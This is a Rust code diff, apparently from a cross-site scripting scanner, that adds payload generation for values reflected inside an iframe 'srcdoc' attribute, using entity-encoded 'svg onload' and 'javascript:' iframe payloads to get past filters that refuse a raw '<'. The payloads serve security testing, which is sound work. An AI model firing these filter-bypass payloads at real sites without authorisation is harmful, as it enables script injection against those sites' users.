@@ -73,9 +73,33 @@ fn element_payloads(param: &Param) -> Vec<String> {
     .to_vec()
 }
 
+/// Markup for a value in a `srcdoc`, which the browser decodes before it parses it:
+/// a filter that takes or refuses a raw `<` may not know the reference.
+fn srcdoc_payloads(param: &Param, page: &str) -> Vec<String> {
+    let is_known =
+        |filter: &FilterFingerprint| filter.allowed.contains(&'<') || filter.encoded.contains(&'<');
+    let in_srcdoc = |segment: &crate::utils::html::segments::Segment| {
+        let is_srcdoc = matches!(&segment.kind, SegmentKind::AttrValue { name, .. }
+            if name.eq_ignore_ascii_case("srcdoc"));
+        let value = &page[segment.start..segment.end];
+        is_srcdoc && find_ascii_ci(value, markers::open_marker()).is_some()
+    };
+    if param.filter.as_ref().is_some_and(is_known) || !segments(page).any(|s| in_srcdoc(&s)) {
+        return Vec::new();
+    }
+    [
+        "&lt;svg onload=alert(1) class={CLASS}&gt;",
+        "&lt;svg/onload=alert(1)&gt;",
+        "&lt;iframe/src=javascript:alert(1)&gt;",
+    ]
+    .map(markers::fill_markers)
+    .to_vec()
+}
+
 /// The payloads for `param`, whose active probe `page` answers. A page that
-/// refused the probe shows nothing of it.
-pub(super) fn payloads(param: &Param, page: &str) -> Vec<String> {
+/// refused the probe shows nothing of it, but `place` may, the page of a value that
+/// it does not refuse.
+pub(super) fn payloads(param: &Param, page: &str, place: &str) -> Vec<String> {
     use crate::encoding::pipeline::EncodingStep;
     // A value that the page checks, with what has to stay in front of it.
     let steps = param.pre_encoding_pipeline.iter().flat_map(|p| &p.steps);
@@ -100,8 +124,12 @@ pub(super) fn payloads(param: &Param, page: &str) -> Vec<String> {
             _ => Vec::new(),
         };
     }
-    if copies::names_element(page) {
+    if copies::names_element(place) {
         return element_payloads(param);
+    }
+    let in_srcdoc = srcdoc_payloads(param, place);
+    if !in_srcdoc.is_empty() {
+        return in_srcdoc;
     }
     let (Some(quote), Some(call)) = (script_quote(param), call(param)) else {
         return Vec::new();
